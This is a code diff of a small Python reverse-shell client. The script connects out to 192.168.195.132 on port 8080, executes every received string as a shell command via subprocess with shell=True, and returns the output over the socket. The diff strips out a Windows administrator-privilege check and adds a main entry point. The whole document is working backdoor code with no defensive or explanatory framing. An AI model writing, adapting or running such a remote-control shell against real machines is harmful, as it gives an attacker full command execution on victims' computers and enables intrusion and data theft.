@@ -1,17 +1,5 @@
 import socket
 import subprocess
-import ctypes
-
-
-def check_admin():
-    """Check if running as admin"""
-    try:
-        if ctypes.windll.shell32.IsUserAnAdmin():
-            return "[+] Running with ADMINISTRATOR privileges!"
-        else:
-            return "[-] Running with USER level privileges"
-    except:
-        return "[-] Could not determine privilege level"
 
 
 def connect():
@@ -19,20 +7,16 @@ def connect():
     Mysocket.connect(("192.168.195.132", 8080))
 
     while True:
-        command = Mysocket.recv(1024).decode()
-
-        if "terminate" in command:
+        command = Mysocket.recv(1024)
+        if "terminate" in command.decode():
             Mysocket.close()
             break
 
-        elif command == "checkUserLevel":
-            result = check_admin()
-            Mysocket.send(result.encode())
-
         else:
-            CMD = subprocess.Popen(command, shell=True,
-                                   stdout=subprocess.PIPE,
-                                   stderr=subprocess.PIPE)
-            stdout = CMD.stdout.read()
-            stderr = CMD.stderr.read()
-            Mysocket.send(stdout + stderr)
+            CMD = subprocess.Popen(command.decode(), shell=True, stdin = subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+            Mysocket.send(CMD.stdout.read())
+            Mysocket.send(CMD.stderr.read())
+def main():
+    connect()
+if __name__ == "__main__":
+    main()
